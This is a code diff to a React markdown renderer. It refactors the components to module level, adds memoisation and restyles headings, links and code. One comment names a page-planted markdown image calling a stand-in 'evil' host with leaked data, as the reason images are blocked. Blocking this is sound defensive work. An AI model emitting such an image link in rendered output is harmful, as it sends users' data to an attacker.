@@ -3,6 +3,7 @@
  */
 import React from 'react';
 import ReactMarkdown from 'react-markdown';
+import type { Components } from 'react-markdown';
 import remarkGfm from 'remark-gfm';
 import remarkMath from 'remark-math';
 import rehypeKatex from 'rehype-katex';
@@ -32,36 +33,29 @@ const scrollToCitation = (event: React.MouseEvent, href: string) => {
   target?.scrollIntoView({ behavior: 'smooth', block: 'center' });
 };
 
-export const MarkdownRenderer: React.FC<MarkdownRendererProps> = ({
-  content,
-  citationIds = [],
-  citationPrefix = 'cite',
-}) => {
-  return (
-    <ReactMarkdown
-      remarkPlugins={[remarkGfm, remarkMath]}
-      rehypePlugins={[rehypeKatex]}
-      className="prose prose-slate max-w-none"
-      components={{
+// Module-level so re-renders keep the same element types; inline ones would remount every link.
+const REMARK_PLUGINS = [remarkGfm, remarkMath];
+const REHYPE_PLUGINS = [rehypeKatex];
+const COMPONENTS: Components = {
         // Never load images: a page-planted ![](https://evil/?data=...) would leak data when rendered
         img: () => null,
         h1: ({ children }) => (
-          <h1 className="mb-4 mt-6 text-2xl font-semibold text-slate-100">
+          <h1 className="mb-4 mt-2 text-2xl font-medium text-slate-50">
             {children}
           </h1>
         ),
         h2: ({ children }) => (
-          <h2 className="mb-3 mt-5 text-xl font-semibold text-slate-200">
+          <h2 className="mb-3 mt-8 text-xl font-medium text-slate-100">
             {children}
           </h2>
         ),
         h3: ({ children }) => (
-          <h3 className="mb-2 mt-4 text-lg font-semibold text-slate-300">
+          <h3 className="mb-2 mt-6 text-base font-medium text-slate-100">
             {children}
           </h3>
         ),
         p: ({ children }) => (
-          <p className="text-slate-300 leading-relaxed mb-4">{children}</p>
+          <p className="mb-4 max-w-[72ch] leading-relaxed text-slate-300">{children}</p>
         ),
         a: ({ href, children }) =>
           href?.startsWith('#cite-') ? (
@@ -69,7 +63,7 @@ export const MarkdownRenderer: React.FC<MarkdownRendererProps> = ({
               <a
                 href={href}
                 onClick={(event) => scrollToCitation(event, href)}
-                className="text-blue-400 hover:text-blue-300 font-semibold no-underline px-0.5"
+                className="rounded-sm px-0.5 font-mono text-[11px] font-medium text-blue-400 no-underline hover:text-blue-300"
               >
                 [{children}]
               </a>
@@ -79,7 +73,7 @@ export const MarkdownRenderer: React.FC<MarkdownRendererProps> = ({
               href={href}
               target="_blank"
               rel="noopener noreferrer"
-              className="text-blue-400 hover:text-blue-300 underline"
+              className="text-slate-100 underline decoration-slate-600 underline-offset-4 hover:decoration-slate-300"
             >
               {children}
             </a>
@@ -91,7 +85,7 @@ export const MarkdownRenderer: React.FC<MarkdownRendererProps> = ({
               {children}
             </code>
           ) : (
-            <code className="bg-slate-800 text-cyan-400 px-1.5 py-0.5 rounded text-sm">
+            <code className="rounded bg-slate-800 px-1.5 py-0.5 text-sm text-slate-200">
               {children}
             </code>
           ),
@@ -130,9 +124,19 @@ export const MarkdownRenderer: React.FC<MarkdownRendererProps> = ({
         td: ({ children }) => (
           <td className="border border-slate-700 px-4 py-2">{children}</td>
         ),
-      }}
-    >
-      {prepareContent(content, citationIds, citationPrefix)}
-    </ReactMarkdown>
-  );
 };
+
+export const MarkdownRenderer: React.FC<MarkdownRendererProps> = React.memo(({
+  content,
+  citationIds = [],
+  citationPrefix = 'cite',
+}) => (
+  <ReactMarkdown
+    remarkPlugins={REMARK_PLUGINS}
+    rehypePlugins={REHYPE_PLUGINS}
+    className="prose prose-slate max-w-none"
+    components={COMPONENTS}
+  >
+    {prepareContent(content, citationIds, citationPrefix)}
+  </ReactMarkdown>
+));
